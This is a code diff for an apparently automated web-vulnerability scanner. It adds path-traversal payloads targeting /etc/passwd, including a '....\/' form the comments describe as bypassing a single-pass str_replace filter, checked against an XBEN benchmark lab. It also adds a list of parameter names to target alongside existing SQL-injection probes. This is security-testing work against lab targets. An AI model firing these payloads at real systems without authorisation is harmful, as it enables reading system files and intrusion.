@@ -307,6 +307,41 @@ def browser_actions_for_form(form: dict[str, Any]) -> list[dict[str, str]]:
 # Unique benign token used to detect input reflection in differential probes.
 DIFF_MARKER = "SAGE_DIFF_MARK7"
 
+# Path traversal reaching a file whose contents cannot be mistaken for anything else. The
+# oracle is already in core.diff_scorer (`root:x:0:0:` present in the crafted response and
+# absent from the baseline), so these only have to be sent.
+#
+# The second form exists because a single-pass filter is the common defence and the obvious
+# payload loses to it. XBEN-079 and the clean set's XBEN-028 both run
+# `str_replace(['../', './', '..\\', '.\\'], '', $id)` once: `../` is stripped outright, and
+# the usual `....//` bypass is then finished off by the `./` rule. `....\/` survives instead -
+# removing `..\` from it leaves `../` - which was verified against the live XBEN-079 container,
+# where it returns /etc/passwd while every other form answers "Post not found".
+#
+# Reading /etc/passwd needs no knowledge of the application and no flag, which is the point:
+# both labs' descriptions name a flag file, and guessing that name proves nothing either way.
+_TRAVERSAL_PAYLOADS = (
+    "../../../../etc/passwd",
+    "....\\/....\\/....\\/....\\/etc/passwd",
+)
+
+
+# Parameter names worth spending two extra requests on a traversal attempt. The file-ish tokens
+# are the obvious ones; the identifier names are here because `include($dir . $id)` is the
+# common shape of the vulnerability - XBEN-079's sink is `id`, not a name containing "file".
+# Deliberately not every parameter: tests/test_request_efficiency.py pins the SQL probe's
+# payload list at two, and that cost guard is right.
+_TRAVERSAL_PARAM_TOKENS = ("file", "path", "page", "template", "view", "doc", "include", "resource")
+_TRAVERSAL_PARAM_NAMES = frozenset({"id", "post", "item", "name", "src"})
+
+
+def is_traversal_candidate(param: str) -> bool:
+    """Whether a parameter name is worth a path-traversal payload."""
+    lowered = str(param or "").lower()
+    if not lowered:
+        return False
+    return lowered in _TRAVERSAL_PARAM_NAMES or any(token in lowered for token in _TRAVERSAL_PARAM_TOKENS)
+
 
 def differential_probe_params_at(
     url: str, param: str, location: str, baseline_value: str, method: str = "GET"
@@ -314,16 +349,16 @@ def differential_probe_params_at(
     """Build ``differential_probe`` params for a specific injection point (any param, in the
     query or a POST/JSON body)."""
     base_value = baseline_value or "1"
+    payloads = [f"{base_value}'", DIFF_MARKER]
+    if is_traversal_candidate(param):
+        payloads.extend(_TRAVERSAL_PAYLOADS)
     return {
         "method": method,
         "url": url,
         "param": param,
         "location": location,
         "baseline_value": base_value,
-        "payloads": [
-            f"{base_value}'",
-            DIFF_MARKER,
-        ],
+        "payloads": payloads,
         "boolean": {"true": f"{base_value} AND 1=1", "false": f"{base_value} AND 1=2"},
         "boolean_variants": [
             pair for pair in generate_boolean_pairs(base_value, limit=6) if pair.get("mode") == "paired"
